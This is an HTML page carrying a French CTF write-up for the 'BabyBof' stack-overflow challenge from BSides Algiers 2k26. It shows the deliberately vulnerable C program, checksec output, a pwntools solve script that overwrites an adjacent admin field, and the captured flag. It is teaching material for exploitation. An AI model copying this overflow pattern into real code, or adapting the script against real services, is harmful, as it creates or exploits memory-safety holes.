@@ -1,0 +1,293 @@
+<!doctype html>
+<html lang="en" data-theme="dark">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>BabyBof — Binary Exploitation writeup | c0ff33</title>
+  <meta name="description" content="Un débordement de name[32] dans une structure qui contient aussi le champ admin : il suffit d&#x27;écrire une valeur non nulle.">
+  <meta name="author" content="c0ff33">
+  <meta name="theme-color" content="#07100c">
+  <meta property="og:title" content="BabyBof — Binary Exploitation writeup | c0ff33">
+  <meta property="og:description" content="Un débordement de name[32] dans une structure qui contient aussi le champ admin : il suffit d&#x27;écrire une valeur non nulle.">
+  <meta property="og:type" content="website">
+  <meta property="og:site_name" content="c0ff33 — CTF Writeups">
+  <meta property="og:image" content="https://marouanemess.github.io/ctf-writeups/assets/img/og.png">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="630">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="BabyBof — Binary Exploitation writeup | c0ff33">
+  <meta name="twitter:description" content="Un débordement de name[32] dans une structure qui contient aussi le champ admin : il suffit d&#x27;écrire une valeur non nulle.">
+  <meta name="twitter:image" content="https://marouanemess.github.io/ctf-writeups/assets/img/og.png">
+  <link rel="icon" type="image/svg+xml" href="../assets/img/favicon.svg">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600;700&family=Space+Grotesk:wght@500;600;700&display=swap" rel="stylesheet">
+  <script>
+(function () {
+  try {
+    var stored = localStorage.getItem('c0ff33-theme');
+    var theme = stored || 'dark';
+    document.documentElement.setAttribute('data-theme', theme);
+    var meta = document.querySelector('meta[name="theme-color"]');
+    if (meta) meta.setAttribute('content', theme === 'light' ? '#f3f6f1' : '#07100c');
+  } catch (e) {}
+})();
+</script>
+  <link rel="stylesheet" href="../assets/css/style.css">
+  
+</head>
+<body id="top" class="article-page">
+<a class="skip-link" href="#main">Skip to content</a>
+
+<header class="site-header">
+  <div class="container header-inner">
+    <a class="brand" href="../index.html" aria-label="c0ff33 home">
+      <span class="brand-prompt">~/</span><span class="brand-name">c0ff33</span><span class="brand-caret" aria-hidden="true">_</span>
+    </a>
+    <nav class="nav" id="site-nav" aria-label="Main navigation">
+      <a href="../index.html#writeups" class="active">Writeups</a>
+      <a href="../index.html#events">Events</a>
+      <a href="../index.html#categories">Categories</a>
+      <a href="../index.html#about">About</a>
+    </nav>
+    <div class="header-actions">
+      <a class="header-cta" href="../index.html#writeups">Browse archive</a>
+      <button class="icon-btn theme-toggle" id="theme-toggle" type="button" aria-label="Switch theme">
+        <svg class="icon-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg><svg class="icon-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a7 7 0 0 0 9.8 9.8Z"/></svg>
+      </button>
+      <button class="icon-btn menu-toggle" id="menu-toggle" type="button" aria-label="Open menu" aria-expanded="false" aria-controls="site-nav">
+        <svg class="icon-menu" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg><svg class="icon-close" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m6 6 12 12M18 6 6 18"/></svg>
+      </button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-progress" id="reading-progress" aria-hidden="true"></div>
+<main id="main">
+  <header class="article-hero" style="--cat:#ff5555">
+    <div class="article-hero-grid" aria-hidden="true"></div>
+    <div class="container">
+      <a class="back-link" href="../index.html#writeups">← All writeups</a>
+      <div class="article-kicker">
+        <a class="badge badge-cat" href="../categories/pwn.html" style="--cat:#ff5555"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="8" y="8" width="8" height="10" rx="4"/><path d="M9 5.5 10.5 8M15 5.5 13.5 8M8 11H5M19 11h-3M8 15H5M19 15h-3M9 19l2-2M15 19l-2-2"/></svg><span>Binary Exploitation</span></a>
+        <span class="kicker-pill">250 pts</span>
+        <span class="badge badge-diff diff-easy">Easy</span>
+        <a class="kicker-pill event-pill" href="../events/bsides-2k26.html">BSides Algiers 2k26</a>
+      </div>
+      <h1>BabyBof</h1>
+      <p class="article-deck">Un débordement de name[32] dans une structure qui contient aussi le champ admin : il suffit d&#x27;écrire une valeur non nulle.</p>
+      <div class="article-meta">
+        <span class="meta-item"><svg class="meta-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>4 min read</span>
+        
+        <span class="status status-solved"><span class="status-dot"></span>Flag captured</span>
+      </div>
+    </div>
+  </header>
+
+  <div class="container article-layout">
+    
+<aside class="article-side" aria-label="Table of contents">
+  <div class="toc-card">
+    <div class="toc-head"><span class="toc-dot"></span> On this page</div>
+    <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-analyse-du-code">2. Analyse du code</a></li><li><a href="#3-exploitation">3. Exploitation</a></li><li><a href="#4-pourquoi-ca-marche">4. Pourquoi ça marche</a></li><li><a href="#5-pieges-de-debutant">5. Pièges de débutant</a></li><li><a href="#6-fichiers-produits">6. Fichiers produits</a></li></ul>
+    <a class="toc-top" href="#top">Back to top ↑</a>
+  </div>
+</aside>
+    <article class="prose" id="article">
+      
+<details class="toc-mobile">
+  <summary><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 7h16M4 12h16M4 17h16"/></svg> On this page</summary>
+  <ul class="toc-list"><li><a href="#1-contexte-et-enonce">1. Contexte et énoncé</a></li><li><a href="#2-analyse-du-code">2. Analyse du code</a></li><li><a href="#3-exploitation">3. Exploitation</a></li><li><a href="#4-pourquoi-ca-marche">4. Pourquoi ça marche</a></li><li><a href="#5-pieges-de-debutant">5. Pièges de débutant</a></li><li><a href="#6-fichiers-produits">6. Fichiers produits</a></li></ul>
+</details>
+      
+<div class="flag-panel is-solved">
+  <div class="flag-head"><span class="flag-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="m5 12 4 4L19 6"/></svg></span><span>FLAG</span><span class="flag-tag">captured</span></div>
+  <div class="flag-value">
+    <code>shellmates{st4ck_n31ghb0urs_c4n_b3_n01sy}</code>
+    <button class="flag-copy" type="button" data-copy="shellmates{st4ck_n31ghb0urs_c4n_b3_n01sy}"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a1 1 0 0 1-1-1V4a1 1 0 0 1 1-1h10a1 1 0 0 1 1 1v1"/></svg> copy</button>
+  </div>
+</div>
+      <ul>
+<li><strong>ID :</strong> 77</li>
+<li><strong>Type :</strong> dynamic</li>
+</ul>
+<h2 id="1-contexte-et-enonce">1. Contexte et énoncé</h2>
+<blockquote>
+<p>Only admins get the flag. Tell me your name.</p>
+</blockquote>
+<p>Le service nous demande notre nom, puis affiche « Admins only. » sauf si nous
+sommes admin. Le dossier contient tout le code source : c&rsquo;est un challenge
+d&rsquo;introduction au débordement de tampon sur la pile (<em>stack buffer overflow</em>).</p>
+<h2 id="2-analyse-du-code">2. Analyse du code</h2>
+<p>Le programme vulnérable tient en quelques lignes :</p>
+<div class="code-block" data-lang="c"><div class="code-head"><span class="code-lang">c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="k">struct</span><span class="w"> </span><span class="nc">user</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">name</span><span class="p">[</span><span class="mi">32</span><span class="p">];</span>
+<span class="w">    </span><span class="kt">int</span><span class="w"> </span><span class="n">admin</span><span class="p">;</span>
+<span class="p">};</span>
+
+<span class="k">static</span><span class="w"> </span><span class="kt">void</span><span class="w"> </span><span class="nf">win</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">char</span><span class="w"> </span><span class="n">buf</span><span class="p">[</span><span class="mi">128</span><span class="p">];</span>
+<span class="w">    </span><span class="kt">int</span><span class="w"> </span><span class="n">fd</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">open</span><span class="p">(</span><span class="s">&quot;flag.txt&quot;</span><span class="p">,</span><span class="w"> </span><span class="n">O_RDONLY</span><span class="p">);</span>
+<span class="w">    </span><span class="kt">ssize_t</span><span class="w"> </span><span class="n">n</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">read</span><span class="p">(</span><span class="n">fd</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">,</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">buf</span><span class="p">));</span>
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">n</span><span class="w"> </span><span class="o">&gt;</span><span class="w"> </span><span class="mi">0</span><span class="p">)</span><span class="w"> </span><span class="n">write</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="n">buf</span><span class="p">,</span><span class="w"> </span><span class="n">n</span><span class="p">);</span>
+<span class="w">    </span><span class="n">_exit</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="kt">int</span><span class="w"> </span><span class="nf">main</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="k">struct</span><span class="w"> </span><span class="nc">user</span><span class="w"> </span><span class="n">u</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span><span class="mi">0</span><span class="p">};</span>
+
+<span class="w">    </span><span class="n">printf</span><span class="p">(</span><span class="s">&quot;Name: &quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="n">u</span><span class="p">.</span><span class="n">name</span><span class="p">,</span><span class="w"> </span><span class="mi">48</span><span class="p">);</span>
+
+<span class="w">    </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">u</span><span class="p">.</span><span class="n">admin</span><span class="p">)</span>
+<span class="w">        </span><span class="n">win</span><span class="p">();</span>
+<span class="w">    </span><span class="n">puts</span><span class="p">(</span><span class="s">&quot;Admins only.&quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span>
+<span class="p">}</span></code></pre></div>
+<p>Deux points sautent aux yeux :</p>
+<ol>
+<li><strong>La structure <code>u</code></strong> est composée de <code>name</code> (32 octets) suivi immédiatement
+   de <code>admin</code> (un <code>int</code>, 4 octets). L&rsquo;offset de <code>admin</code> est donc <code>0x20</code> (32).</li>
+<li><strong>La lecture</strong> <code>read(0, u.name, 48)</code> autorise 48 octets alors que <code>name</code>
+   n&rsquo;en fait que 32. On peut donc écrire 16 octets au-delà de <code>name</code>, et
+   notamment écraser <code>u.admin</code>.</li>
+</ol>
+<p>Le programme initialise <code>u</code> à zéro (<code>struct user u = {0}</code>), donc par défaut
+<code>u.admin == 0</code>. Il suffit de rendre <code>u.admin</code> différent de zéro : n&rsquo;importe
+quelle valeur non nulle fonctionne, pas seulement 1.</p>
+<p>Vérifions les protections du binaire :</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ file chall
+chall: ELF 64-bit LSB pie executable, x86-64, ..., not stripped
+
+$ checksec --file=chall      # via pwntools : ELF(&#39;./chall&#39;).checksec()
+RELRO: Full RELRO
+Stack: No canary found
+NX: Enabled
+PIE: Enabled</code></pre></div>
+<p>Peu importe le PIE ici : on ne détourne pas l&rsquo;exécution vers une adresse
+arbitraire. On modifie simplement une variable voisine sur la pile, et le
+programme appelle lui-même <code>win()</code>.</p>
+<p><img loading="lazy" decoding="async" alt="Ghidra — décompilation de main() pour BabyBof" src="../assets/img/bsides/ghidra-babybof.png"></p>
+<p><em>Capture Ghidra : <code>main()</code> appelle <code>win()</code> si le champ <code>admin</code> de la structure est non nul.</em></p>
+<h2 id="3-exploitation">3. Exploitation</h2>
+<p>On envoie :</p>
+<ul>
+<li>32 octets quelconques pour remplir <code>name</code> ;</li>
+<li>4 octets pour <code>admin</code>, par exemple <code>p32(1)</code> (<code>\x01\x00\x00\x00</code>).</li>
+</ul>
+<p>Le script complet est dans <code>challenges/warmup/babybof/solve.py</code> :</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">p</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s2">&quot;warmup-baby-bof.challenges.bsides.shellmates.club&quot;</span><span class="p">,</span> <span class="mi">12002</span><span class="p">)</span>
+<span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;Name: &quot;</span><span class="p">)</span>
+<span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mi">32</span> <span class="o">+</span> <span class="n">p32</span><span class="p">(</span><span class="mi">1</span><span class="p">))</span>
+<span class="nb">print</span><span class="p">(</span><span class="n">p</span><span class="o">.</span><span class="n">recvall</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">5</span><span class="p">)</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="n">errors</span><span class="o">=</span><span class="s2">&quot;replace&quot;</span><span class="p">))</span></code></pre></div>
+<p>Résultat contre le service distant :</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{st4ck_n31ghb0urs_c4n_b3_n01sy}</code></pre></div>
+<h2 id="4-pourquoi-ca-marche">4. Pourquoi ça marche</h2>
+<p>La pile contient le champ <code>u.name</code> suivi du champ <code>u.admin</code>. <code>read</code> ne s&rsquo;arrête
+pas au bout de 32 octets : il écrit les 48 octets demandés à partir de
+l&rsquo;adresse de <code>u.name</code>. Les octets 32 à 35 arrivent donc exactement sur
+<code>u.admin</code>. Quand le programme teste <code>if (u.admin)</code>, la valeur vaut 1 et
+<code>win()</code> lit puis affiche <code>flag.txt</code>.</p>
+<h2 id="5-pieges-de-debutant">5. Pièges de débutant</h2>
+<ul>
+<li><strong>Croire que <code>read(0, u.name, 48)</code> est sûr parce que la taille est bornée.</strong>
+  La borne (48) est supérieure à la taille du champ (32) : c&rsquo;est justement le
+  bug.</li>
+<li><strong>Penser qu&rsquo;il faut écrire <code>"admin"</code> dans <code>name</code>.</strong> Le test ne porte pas sur
+  le nom mais sur l&rsquo;entier <code>admin</code> placé après.</li>
+<li><strong>Envoyer un <code>p64(1)</code> au lieu de <code>p32(1)</code>.</strong> <code>admin</code> est un <code>int</code> de 4 octets ;
+  écrire 8 octets continue d&rsquo;écraser la pile au-delà du champ. Ça peut
+  fonctionner par chance, mais <code>p32(1)</code> est la taille exacte.</li>
+<li><strong>Oublier <code>recvuntil(b"Name: ")</code></strong> : envoyer le payload trop tôt peut le
+  faire consommer par autre chose ou le perdre. En pratique, attendre le prompt
+  rend l&rsquo;exploit fiable.</li>
+</ul>
+<h2 id="6-fichiers-produits">6. Fichiers produits</h2>
+<ul>
+<li><code>challenges/warmup/babybof/solve.py</code> — exploit testé contre le service distant</li>
+<li><code>challenges/warmup/babybof/chall</code> — binaire extrait de <code>dist.zip</code></li>
+</ul>
+
+      <div class="article-end">
+        <div class="article-end-line"></div>
+        <span class="mono">// end of writeup</span>
+      </div>
+
+      <nav class="post-nav" aria-label="Writeup navigation">
+        <a class="post-nav-link prev" href="sanity-check.html" style="--cat:#c792ea"><span class="post-nav-label">← Previous writeup</span><strong>Sanity Check</strong><span class="post-nav-cat">Misc</span></a>
+        <a class="post-nav-link next" href="babyheap.html" style="--cat:#ff5555"><span class="post-nav-label">→ Next writeup</span><strong>BabyHeap</strong><span class="post-nav-cat">Binary Exploitation</span></a>
+      </nav>
+    </article>
+  </div>
+
+  <section class="section related-section">
+    <div class="container">
+      <div class="section-head related-head">
+        <div>
+          <span class="eyebrow">Keep reading</span>
+          <h2>More in Binary Exploitation</h2>
+        </div>
+        <a class="text-link" href="../categories/pwn.html">View category <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M5 12h14M13 6l6 6-6 6"/></svg></a>
+      </div>
+      <div class="mini-grid">
+        
+<a class="mini-card" href="../writeups/babyheap.html" style="--cat:#ff5555">
+  <span class="mini-cat">Binary Exploitation</span>
+  <span class="mini-title">BabyHeap</span>
+  <span class="mini-foot">250 pts <span class="mini-arrow">→</span></span>
+</a>
+<a class="mini-card" href="../writeups/babyret2win.html" style="--cat:#ff5555">
+  <span class="mini-cat">Binary Exploitation</span>
+  <span class="mini-title">BabyRet2Win</span>
+  <span class="mini-foot">250 pts <span class="mini-arrow">→</span></span>
+</a>
+<a class="mini-card" href="../writeups/ndayresearcher.html" style="--cat:#ff5555">
+  <span class="mini-cat">Binary Exploitation</span>
+  <span class="mini-title">NDayResearcher</span>
+  <span class="mini-foot">500 pts <span class="mini-arrow">→</span></span>
+</a>
+      </div>
+    </div>
+  </section>
+</main>
+
+<footer class="site-footer">
+  <div class="container footer-inner">
+    <div class="footer-brand">
+      <a class="brand brand-sm" href="../index.html"><span class="brand-prompt">~/</span><span class="brand-name">c0ff33</span></a>
+      <p>CTF writeups, lab notes and the occasional dead end.<br>Written by c0ff33, rendered for the web.</p>
+    </div>
+    <div class="footer-links">
+      <div>
+        <span class="footer-title">Explore</span>
+        <a href="../index.html#writeups">All writeups</a>
+        <a href="../index.html#events">Events</a>
+        <a href="../index.html#categories">Categories</a>
+        <a href="../index.html#about">About</a>
+      </div>
+      <div>
+        <span class="footer-title">Categories</span>
+        <a href="../categories/web.html">Web</a>
+        <a href="../categories/forensics.html">Forensics</a>
+        <a href="../categories/misc.html">Misc</a>
+        <a href="../categories/rev.html">Reverse Engineering</a>
+        <a href="../categories/crypto.html">Cryptography</a>
+        <a href="../categories/pwn.html">Binary Exploitation</a>
+        <a href="../categories/blockchain.html">Blockchain</a>
+        <a href="../categories/game.html">Game</a>
+        <a href="../categories/osint.html">OSINT</a>
+      </div>
+    </div>
+  </div>
+  <div class="container footer-bottom">
+    <span>© 2026 c0ff33. All flags captured ethically.</span>
+    <span class="footer-build">built with python + markdown <span class="accent">·</span> no trackers</span>
+  </div>
+</footer>
+<button class="to-top" id="to-top" type="button" aria-label="Back to top"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M12 19V5M6 11l6-6 6 6"/></svg></button>
+<div class="toast" id="toast" role="status" aria-live="polite"></div>
+<script src="../assets/js/app.js" defer></script>
+</body>
+</html>
